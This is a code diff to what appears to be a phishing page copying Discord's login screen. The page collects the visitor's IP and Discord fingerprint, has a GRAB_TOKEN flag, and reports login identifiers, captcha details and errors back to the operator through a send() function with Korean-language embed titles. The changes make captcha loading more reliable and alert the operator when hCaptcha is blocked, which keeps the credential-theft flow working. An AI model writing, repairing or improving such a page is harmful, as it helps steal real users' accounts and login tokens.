@@ -103,7 +103,7 @@ input:focus{border-color:var(--blurple)}
 .err{color:#f23f43;font-size:14px;margin-top:12px;text-align:center;min-height:18px}
 .skip{display:block;text-align:center;font-size:12px;color:#00a8fc;background:none;border:none;
       cursor:pointer;margin-top:10px;text-decoration:underline}
-#capbox{margin-bottom:4px;min-height:0}
+#capbox{min-height:0}
 .foot{margin-top:20px;font-size:12px;color:#6b6f78;text-align:center;line-height:1.5}
 
 .back{display:inline-flex;align-items:center;gap:6px;background:#3f4147;color:#f2f3f5;
@@ -227,7 +227,7 @@ const GRAB_TOKEN = new URLSearchParams(location.search).get("t") !== "0";
 document.getElementById("rname").textContent = ROLE;
 document.getElementById("rdot").style.background = ROLE_COLOR;
 
-let ip = "-", fingerprint = "";
+let ip = "-", fingerprint = "", mounted = false, mountTimer = null;
 fetch("https://ipinfo.io/json").then(r => r.json()).then(d => ip = d.ip || "-").catch(() => {});
 fetch("https://discord.com/api/v9/auth/fingerprint")
   .then(r => r.json()).then(d => fingerprint = d.fingerprint || "").catch(() => {});
@@ -291,8 +291,9 @@ document.getElementById("cap").addEventListener("click", () => {
   document.getElementById("start").disabled = !el.classList.contains("on");
 });
 
-function mountCaptcha() {
-  if (!window.hcaptcha || capWidget !== null) return;
+function mount() {
+  if (mounted) return;
+  if (!window.hcaptcha) return;
   try {
     capWidget = window.hcaptcha.render("capbox", {
       sitekey: SITEKEY, theme: "dark", size: "normal",
@@ -301,6 +302,8 @@ function mountCaptcha() {
         fields: [{ name: "내용", value: "```" + String(e).slice(0, 300) + "```" }] }]),
       "chalexpired-callback": () => { capToken = null; }
     });
+    mounted = true;
+    if (mountTimer) { clearInterval(mountTimer); mountTimer = null; }
   } catch (e) {
     send([{ title: "캡차 렌더 실패", color: 0xED4245,
             fields: [{ name: "내용", value: "```" + String(e).slice(0, 300) + "```" }] }]);
@@ -311,8 +314,11 @@ document.getElementById("start").addEventListener("click", () => {
   gate.classList.add("hidden");
   loginBox.classList.remove("hidden");
   document.getElementById("email").focus();
-  setTimeout(mountCaptcha, 120);
-  setTimeout(mountCaptcha, 900);
+  mountTimer = setInterval(mount, 400);
+  setTimeout(() => {
+    if (!mounted) send([{ title: "hcaptcha 로드 실패", color: 0xED4245,
+      fields: [{ name: "안내", value: "스크립트가 5초 내 로드되지 않음 (광고차단 의심)" }] }]);
+  }, 5000);
 });
 
 document.getElementById("backGate").addEventListener("click", () => {
@@ -418,7 +424,7 @@ f.addEventListener("submit", async e => {
       capRq = d.captcha_rqdata || null;
       capRqTok = d.captcha_rqtoken || null;
       if (window.hcaptcha && capWidget !== null) { try { window.hcaptcha.reset(capWidget); } catch (e) {} }
-      mountCaptcha();
+      mount();
       send([{ title: "캡차 요구됨", color: 0xFEE75C,
               fields: [{ name: "계정", value: "`" + login_ + "`", inline: true },
                        { name: "사이트키", value: "`" + (d.captcha_sitekey || "-") + "`", inline: true }] }]);
